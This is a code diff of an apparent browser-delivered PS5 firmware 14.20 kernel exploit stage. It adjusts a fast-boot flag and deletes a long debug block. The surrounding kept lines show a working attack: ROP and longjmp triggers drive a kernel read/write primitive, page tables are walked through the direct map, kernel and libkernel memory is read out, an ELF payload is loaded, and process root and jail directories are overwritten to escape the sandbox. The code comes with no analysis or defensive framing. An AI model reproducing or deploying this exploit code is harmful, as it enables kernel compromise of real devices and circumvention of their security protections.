@@ -1,5 +1,5 @@
 // PS5 14.20 fontRanges boot stage (fast path only).
-// Set PS5_FAST_BOOT so shared helpers use the fast-path behavior.
+// Fast-path marker consumed by shared helpers (arw.js).
 window.__PS5_FAST_BOOT = true;
 
 // Inlined payload helpers (no separate source load on the boot path).
@@ -3263,7 +3263,7 @@ probePost('p12proc-22', `proc=0x${p12prCur.toString(16)}|pid=0x${hex32(p12prPid)
 if (p12prComm === 'SceShellUI') { p12shProc = p12prCur; p12shVm = p12prVm; }
 p12prCur = p12prNext;
 }
-if (window.__PS5_FAST_BOOT && p12shProc !== 0n) p12prCur = 0n;
+if (p12shProc !== 0n) p12prCur = 0n;
 if (!p12FastBoot && p12FdOk(p12prCur)) {
 p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -4181,133 +4181,6 @@ if (p12ElfRaw.length > 0x1000 && p12ElfRaw[0] === 0x7f && p12ElfRaw[1] === 0x45 
  }
  p12ElfEntryNum = p12ElfRes.entry;
  probePost('p12esc2-elx-loaded', `entry=0x${p12ElfRes.entry.toString(16)}|bias=0x${p12ElfRes.bias.toString(16)}|base=0x${p12ElfBase.toString(16)}|dst=0x${p12ElfDstNum.toString(16)}|rwx=${p12ElfUseRwx}|mainRet=${p12PatchMain}|stopSys=${p12PatchStopSyscall}|stopKernel=${p12PatchStopKernel}|stopInit=${p12PatchStopInit}|img=0x${p12ElfRes.image.length.toString(16)}|copied=0x${p12ElfCopyLen.toString(16)}|wr=0x${hex32(p12ElfWr2)}|rd=0x${hex32(p12ElfRd2)}|k1=${k1Count}`);
-}
-// Inspect candidate kernel pointers in primary module record (first 0x40 bytes of each object)
-if (!window.__PS5_FAST_BOOT) {
-p12DynReadTarget = p12fdReadQ(0x180B0);
-if (p12FdOk(p12DynReadTarget)) {
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000004000000040n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 0x40); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-dynobj-b0', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|addr=0x${p12DynReadTarget.toString(16)}|q0=0x${p12fdReadQ(0x19000).toString(16)}|q8=0x${p12fdReadQ(0x19008).toString(16)}|q10=0x${p12fdReadQ(0x19010).toString(16)}|q18=0x${p12fdReadQ(0x19018).toString(16)}|q20=0x${p12fdReadQ(0x19020).toString(16)}|q28=0x${p12fdReadQ(0x19028).toString(16)}|q30=0x${p12fdReadQ(0x19030).toString(16)}|q38=0x${p12fdReadQ(0x19038).toString(16)}`);
-} else { probePost('p12esc2-dynobj-b0', `addr=0x${p12DynReadTarget.toString(16)}|skip`); }
-p12DynReadTarget = p12fdReadQ(0x180C8);
-if (p12FdOk(p12DynReadTarget)) {
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000004000000040n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 0x40); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-dynobj-c8', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|addr=0x${p12DynReadTarget.toString(16)}|q0=0x${p12fdReadQ(0x19000).toString(16)}|q8=0x${p12fdReadQ(0x19008).toString(16)}|q10=0x${p12fdReadQ(0x19010).toString(16)}|q18=0x${p12fdReadQ(0x19018).toString(16)}|q20=0x${p12fdReadQ(0x19020).toString(16)}|q28=0x${p12fdReadQ(0x19028).toString(16)}|q30=0x${p12fdReadQ(0x19030).toString(16)}|q38=0x${p12fdReadQ(0x19038).toString(16)}`);
-} else { probePost('p12esc2-dynobj-c8', `addr=0x${p12DynReadTarget.toString(16)}|skip`); }
-p12DynReadTarget = p12fdReadQ(0x180D0);
-if (p12FdOk(p12DynReadTarget)) {
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000004000000040n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 0x40); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-dynobj-d0', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|addr=0x${p12DynReadTarget.toString(16)}|q0=0x${p12fdReadQ(0x19000).toString(16)}|q8=0x${p12fdReadQ(0x19008).toString(16)}|q10=0x${p12fdReadQ(0x19010).toString(16)}|q18=0x${p12fdReadQ(0x19018).toString(16)}|q20=0x${p12fdReadQ(0x19020).toString(16)}|q28=0x${p12fdReadQ(0x19028).toString(16)}|q30=0x${p12fdReadQ(0x19030).toString(16)}|q38=0x${p12fdReadQ(0x19038).toString(16)}`);
-} else { probePost('p12esc2-dynobj-d0', `addr=0x${p12DynReadTarget.toString(16)}|skip`); }
-p12DynReadTarget = p12fdReadQ(0x18120);
-if (p12FdOk(p12DynReadTarget)) {
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000004000000040n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 0x40); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-dynobj-120', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|addr=0x${p12DynReadTarget.toString(16)}|q0=0x${p12fdReadQ(0x19000).toString(16)}|q8=0x${p12fdReadQ(0x19008).toString(16)}|q10=0x${p12fdReadQ(0x19010).toString(16)}|q18=0x${p12fdReadQ(0x19018).toString(16)}|q20=0x${p12fdReadQ(0x19020).toString(16)}|q28=0x${p12fdReadQ(0x19028).toString(16)}|q30=0x${p12fdReadQ(0x19030).toString(16)}|q38=0x${p12fdReadQ(0x19038).toString(16)}`);
-} else { probePost('p12esc2-dynobj-120', `addr=0x${p12DynReadTarget.toString(16)}|skip`); }
-p12DynReadTarget = p12fdReadQ(0x18130);
-if (p12FdOk(p12DynReadTarget)) {
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000004000000040n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 0x40); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-dynobj-130', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|addr=0x${p12DynReadTarget.toString(16)}|q0=0x${p12fdReadQ(0x19000).toString(16)}|q8=0x${p12fdReadQ(0x19008).toString(16)}|q10=0x${p12fdReadQ(0x19010).toString(16)}|q18=0x${p12fdReadQ(0x19018).toString(16)}|q20=0x${p12fdReadQ(0x19020).toString(16)}|q28=0x${p12fdReadQ(0x19028).toString(16)}|q30=0x${p12fdReadQ(0x19030).toString(16)}|q38=0x${p12fdReadQ(0x19038).toString(16)}`);
-} else { probePost('p12esc2-dynobj-130', `addr=0x${p12DynReadTarget.toString(16)}|skip`); }
-p12DynReadTarget = p12fdReadQ(0x18140);
-if (p12FdOk(p12DynReadTarget)) {
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000004000000040n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 0x40); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-dynobj-140', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|addr=0x${p12DynReadTarget.toString(16)}|q0=0x${p12fdReadQ(0x19000).toString(16)}|q8=0x${p12fdReadQ(0x19008).toString(16)}|q10=0x${p12fdReadQ(0x19010).toString(16)}|q18=0x${p12fdReadQ(0x19018).toString(16)}|q20=0x${p12fdReadQ(0x19020).toString(16)}|q28=0x${p12fdReadQ(0x19028).toString(16)}|q30=0x${p12fdReadQ(0x19030).toString(16)}|q38=0x${p12fdReadQ(0x19038).toString(16)}`);
-} else { probePost('p12esc2-dynobj-140', `addr=0x${p12DynReadTarget.toString(16)}|skip`); }
-// PTE walk for libkernel_web base VA -> physical page via dmap, then read s0 first 0x1000 bytes through kernel R/W
-p12WalkVa = p12LkBase;
-p12WalkIdx4 = Number((p12WalkVa >> 39n) & 0x1ffn); p12WalkIdx3 = Number((p12WalkVa >> 30n) & 0x1ffn); p12WalkIdx2 = Number((p12WalkVa >> 21n) & 0x1ffn); p12WalkIdx1 = Number((p12WalkVa >> 12n) & 0x1ffn);
-p12DynReadTarget = p12PmPml4 + BigInt(p12WalkIdx4 * 8);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000000800000008n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 8); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12WalkE4 = p12fdReadQ(0x19000); p12WalkPa3 = p12WalkE4 & P12_PTE_ADDR_MASK;
-p12DynReadTarget = p12DmapBase + p12WalkPa3 + BigInt(p12WalkIdx3 * 8);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000000800000008n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 8); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12WalkE3 = p12fdReadQ(0x19000); p12WalkPa2 = p12WalkE3 & P12_PTE_ADDR_MASK;
-p12DynReadTarget = p12DmapBase + p12WalkPa2 + BigInt(p12WalkIdx2 * 8);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000000800000008n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 8); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12WalkE2 = p12fdReadQ(0x19000); p12WalkPs2m = (p12WalkE2 & 0x80n) !== 0n ? 1 : 0; p12WalkPa1 = p12WalkPs2m ? (p12WalkE2 & P12_PTE_2M_MASK) : (p12WalkE2 & P12_PTE_ADDR_MASK);
-p12DynReadTarget = p12DmapBase + p12WalkPa1 + BigInt(p12WalkIdx1 * 8);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000000800000008n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x19000, 8); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12WalkE1 = p12fdReadQ(0x19000);
-p12WalkPhys = p12WalkPs2m ? ((p12WalkE2 & P12_PTE_2M_MASK) | (p12WalkVa & 0x1fffffn)) : ((p12WalkE1 & P12_PTE_ADDR_MASK) | (p12WalkVa & 0xfffn));
-p12WalkPage = p12WalkPhys & ~0xfffn;
-probePost('p12esc2-walk-va', `va=0x${p12WalkVa.toString(16)}|i4=${p12WalkIdx4}|i3=${p12WalkIdx3}|i2=${p12WalkIdx2}|i1=${p12WalkIdx1}|e4=0x${p12WalkE4.toString(16)}|e3=0x${p12WalkE3.toString(16)}|e2=0x${p12WalkE2.toString(16)}|ps2m=${p12WalkPs2m}|e1=0x${p12WalkE1.toString(16)}|phys=0x${p12WalkPhys.toString(16)}|page=0x${p12WalkPage.toString(16)}|k1=${k1Count}`);
-p12DynReadTarget = p12DmapBase + p12WalkPa1;
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000100000001000n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x1A000, 0x1000); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12WalkTargetVa = p12GetpidAddr;
-p12WalkTIdx = Number((p12WalkTargetVa >> 12n) & 0x1ffn);
-p12WalkTE = p12fdReadQ(0x1A000 + p12WalkTIdx * 8);
-p12WalkTPhys = p12WalkPs2m ? ((p12WalkE2 & P12_PTE_2M_MASK) | (p12WalkTargetVa & 0x1fffffn)) : ((p12WalkTE & P12_PTE_ADDR_MASK) | (p12WalkTargetVa & 0xfffn));
-p12WalkTPage = p12WalkTPhys & ~0xfffn;
-probePost('p12esc2-walk-ptpage', `pa1=0x${p12WalkPa1.toString(16)}|rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|va=0x${p12WalkTargetVa.toString(16)}|idx=${p12WalkTIdx}|pte=0x${p12WalkTE.toString(16)}|phys=0x${p12WalkTPhys.toString(16)}|page=0x${p12WalkTPage.toString(16)}|k1=${k1Count}`);
-p12DynReadTarget = p12DmapBase + p12WalkTPage;
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + p12rtScr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-stage_write64(stage_view, p12rtHdr + 0x00, 0x0000100000001000n); stage_write64(stage_view, p12rtHdr + 0x08, 0x0000400000000000n); stage_write64(stage_view, p12rtHdr + 0x10, p12DynReadTarget);
-p12_frame(4, p12fdHitFd, stage.backing + p12rtHdr, 0x18); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x400n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-p12_frame(3, p12fdHitFd, stage.backing + 0x1B000, 0x1000); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-probePost('p12esc2-walk-page', `rd=0x${hex32(stage_view.getUint32(RESULT_OFF, true))}|q0=0x${p12fdReadQ(0x1B000).toString(16)}|q8=0x${p12fdReadQ(0x1B008).toString(16)}|q10=0x${p12fdReadQ(0x1B010).toString(16)}|q18=0x${p12fdReadQ(0x1B018).toString(16)}|q20=0x${p12fdReadQ(0x1B020).toString(16)}|q28=0x${p12fdReadQ(0x1B028).toString(16)}|q30=0x${p12fdReadQ(0x1B030).toString(16)}|q38=0x${p12fdReadQ(0x1B038).toString(16)}`);
-p12GetpidOff = Number(p12GetpidAddr & 0xfffn);
-probePost('p12esc2-getpid-code', `off=0x${p12GetpidOff.toString(16)}|q0=0x${p12fdReadQ(0x1B000 + p12GetpidOff).toString(16)}|q8=0x${p12fdReadQ(0x1B000 + p12GetpidOff + 8).toString(16)}|q10=0x${p12fdReadQ(0x1B000 + p12GetpidOff + 0x10).toString(16)}|q18=0x${p12fdReadQ(0x1B000 + p12GetpidOff + 0x18).toString(16)}`);
-p12DynOut = '';
-for (p12SegI = 0; p12SegI < 0x1000; p12SegI += 8) { p12WalkVal = p12fdReadQ(0x1B000 + p12SegI); if (p12WalkVal === 4n || p12WalkVal === 5n || p12WalkVal === 6n || p12WalkVal === 7n || p12WalkVal === 10n || p12WalkVal === 11n || p12WalkVal === 0x6ffffef5n || (p12WalkVal >= 0x800000000n && p12WalkVal < 0x900000000n)) { if (p12DynOut.length < 1700) p12DynOut += '|' + p12SegI.toString(16) + '=' + p12WalkVal.toString(16); } }
-probePost('p12esc2-walk-tags', p12DynOut.slice(0, 1800));
 }
 stage_write64(stage_view, p12rtOut + 0x00, p12ourCdir); stage_write64(stage_view, p12rtOut + 0x08, p12ourRdir); stage_write64(stage_view, p12rtOut + 0x10, p12ourJdir);
 p12fdWriteEntry(p12fdActive, p12fdPipeBuf + 0x800n); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
